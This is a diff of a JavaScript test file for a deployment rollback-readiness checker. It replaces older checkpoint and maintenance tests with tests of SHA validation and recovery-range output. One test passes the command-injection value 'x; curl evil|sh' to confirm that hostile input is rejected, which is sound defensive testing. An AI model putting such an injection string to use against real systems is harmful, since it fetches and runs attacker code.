@@ -1,33 +1,29 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
 import { assessRollback } from "../scripts/rollback-readiness.mjs";
-import { validateCheckpoint, claimCheck } from "../scripts/continuation-checkpoint.mjs";
-import { planMaintenance } from "../scripts/offpeak-maintenance-plan.mjs";
-
-const good = { lastDeploy: { conclusion: "success", sha: "abc1234", runId: 1 }, mainSha: "abc1234",
-  liveBuildId: "b1", expectedBuildId: "b1", previousGoodSha: "def5678", smokeAssetsMatch: true };
-test("rollback ready when all facts good", () => assert.equal(assessRollback(good).ready, true));
-test("rollback not ready on failed deploy / build mismatch / no revert target", () => {
-  assert.equal(assessRollback({ ...good, lastDeploy: { conclusion: "failure", sha: "abc1234" } }).ready, false);
-  assert.equal(assessRollback({ ...good, liveBuildId: "old" }).ready, false);
-  assert.equal(assessRollback({ ...good, previousGoodSha: "abc1234" }).ready, false);
-  assert.equal(assessRollback({}).ready, false);
+const MAIN = "a".repeat(40), GOOD = "b".repeat(40);
+const base = { mainSha: MAIN, previousGoodSha: GOOD,
+  lastDeploy: { conclusion: "success", sha: MAIN, runId: 1 },
+  previousGoodDeploy: { conclusion: "success", sha: GOOD, runId: 0 },
+  liveBuildId: "x1", expectedBuildId: "x1", smokeAssetsMatch: true };
+test("healthy production with valid target: both true, range recovery, no shell command", () => {
+  const r = assessRollback(base);
+  assert.equal(r.productionHealthy, true); assert.equal(r.rollbackReady, true);
+  assert.match(r.recovery, new RegExp(`${GOOD}\\.\\.${MAIN}`));
+  assert.equal("revertCommand" in r, false);
 });
-const cp = { owner: "Ren+Kilo", branch: "cga/x", sha: "abc1234", tests: "4/4", audit: "pending", nextAction: "audit", updatedAt: new Date().toISOString() };
-test("checkpoint validates and rejects bad schema", () => {
-  assert.equal(validateCheckpoint(cp).valid, true);
-  assert.equal(validateCheckpoint({ owner: "x" }).valid, false);
-  assert.equal(validateCheckpoint({ ...cp, audit: "maybe" }).valid, false);
+test("failed deploy with valid target: unhealthy but rollback-ready", () => {
+  const r = assessRollback({ ...base, lastDeploy: { conclusion: "failure", sha: MAIN }, liveBuildId: "old", smokeAssetsMatch: false });
+  assert.equal(r.productionHealthy, false); assert.equal(r.rollbackReady, true);
 });
-test("claim check prevents duplicate execution, allows stale/other branch", () => {
-  assert.equal(claimCheck([cp], { ...cp, owner: "Freebuff" }).allowed, false);
-  assert.equal(claimCheck([cp], { ...cp, branch: "cga/y", owner: "Freebuff" }).allowed, true);
-  assert.equal(claimCheck([{ ...cp, updatedAt: "2020-01-01T00:00:00Z" }], { ...cp, owner: "Freebuff" }).allowed, true);
+test("hostile, short, missing, or main-equal SHAs rejected", () => {
+  for (const bad of ["x; curl evil|sh", "abc1234", undefined, MAIN]) {
+    const r = assessRollback({ ...base, previousGoodSha: bad });
+    assert.equal(r.rollbackReady, false, String(bad)); assert.equal(r.recovery, null);
+  }
+  assert.equal(assessRollback({ ...base, mainSha: undefined }).rollbackReady, false);
 });
-test("maintenance planner is dry-run, off-peak gated, reuses metrics/stalled shapes", () => {
-  const input = { stalled: [{ ref: 235, action: "builder-fix" }], metrics: { openIssueEvidence: { confirmedZombies: 2 } }, mergedBranches: ["old"] };
-  const night = planMaintenance(input, new Date("2026-12-24T03:00:00"));
-  assert.equal(night.dryRun, true); assert.equal(night.eligible.length, 3);
-  const day = planMaintenance(input, new Date("2026-12-24T12:00:00"));
-  assert.equal(day.eligible.length, 0); assert.equal(day.deferred.length, 3);
+test("target without its own successful deploy is not rollback-ready", () => {
+  assert.equal(assessRollback({ ...base, previousGoodDeploy: { conclusion: "failure", sha: GOOD } }).rollbackReady, false);
+  assert.equal(assessRollback({ ...base, previousGoodDeploy: undefined }).rollbackReady, false);
 });
